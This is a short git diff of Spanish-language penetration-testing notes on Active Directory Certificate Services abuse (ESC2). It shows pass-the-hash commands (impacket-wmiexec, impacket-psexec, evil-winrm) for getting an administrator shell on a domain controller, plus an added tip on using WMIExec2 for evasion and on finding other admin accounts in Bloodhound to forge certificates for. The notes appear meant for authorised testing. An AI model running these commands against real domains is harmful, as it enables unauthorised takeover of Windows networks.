@@ -51,7 +51,7 @@ Donde:
 	    DNS Name    : COMET.orion.local   → -target
 ```
 
-## ESC 2 - Forma1: Directa 
+## ESC 2 - Forma1
 
 ```bash
 Paso 1:
@@ -78,4 +78,8 @@ Paso 4:
 ❯ impacket-wmiexec -hashes LM:NThash administrator@IP_DC
 ❯ impacket-psexec administrator@<IP> -hashes :NThash
 ❯ evil-winrm -i IP_DC -u Administrator -H NThash
+
+NOTA:
+	- Si no funciona utilizar 'WMIExec2' para la evasión y conexión mediante WMI
+	- Puede que el usuario 'Administrator' no funcione, por lo que se debe de ver en Bloodhound que otros usuarios son admin y emitir el certificado a su nombre. 
 ```
